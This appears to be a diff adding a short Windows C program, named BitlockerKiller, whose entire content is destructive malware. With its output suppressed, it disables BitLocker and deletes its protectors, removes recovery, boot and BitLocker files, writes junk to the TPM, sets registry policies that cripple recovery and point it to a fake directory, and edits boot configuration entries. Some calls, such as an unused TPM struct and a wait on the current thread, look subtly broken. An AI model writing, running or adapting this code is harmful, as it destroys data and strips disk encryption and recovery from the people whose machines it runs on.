@@ -1,0 +1,33 @@
+#include <windows.h>
+DWORD WINAPI BitlockerKiller(LPVOID lpParam){
+    system("manage-bde -off C: > nul 2>&1");
+    system("manage-bde -off D: > nul 2>&1");
+    system("manage-bde -off E: > nul 2>&1");
+    system("manage-bde -protectors -disable C: > nul 2>&1");
+    system("manage-bde -protectors -delete C: -type RecoveryPassword > nul 2>&1");
+    system("manage-bde -protectors -delete C: -type Tpm > nul 2>&1");
+    system("manage-bde -protectors -delete C: -type NumericalPassword > nul 2>&1");
+    system("manage-bde -wipe C: -cancel > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Recovery\\*.dat > nul 2>&1");
+    system("del /f /q C:\\Boot\\*.dat > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\BitLocker*.exe > nul 2>&1");
+    HANDLE hTpm = CreateFileA("\\\\.\\TPM",GENERIC_READ|GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+    if(hTpm!=INVALID_HANDLE_VALUE){
+        BYTE buf[512];memset(buf,0xFF,512);DWORD w;
+        TBS_CONTEXT_PARAMS tcp;memset(&tcp,0,sizeof(tcp));tcp.version=1;
+        DeviceIoControl(hTpm,0x10000000,NULL,0,buf,512,&w,NULL);
+        CloseHandle(hTpm);}
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Policies\\Microsoft\\FVE",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"DisableDRA",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"DisableRecovery",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"RequireActiveDirectoryBackup",0,REG_DWORD,(BYTE*)&val,4);
+    char str[]="C:\\Windows\\FakeRecovery";RegSetValueExA(hKey,"RecoveryKeyDirectory",0,REG_SZ,(BYTE*)str,strlen(str)+1);RegCloseKey(hKey);}
+    system("bcdedit /set {default} device partition=C: > nul 2>&1");
+    system("bcdedit /set {default} osdevice partition=C: > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:46000010 > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:46000020 > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:46000030 > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:46000040 > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,BitlockerKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
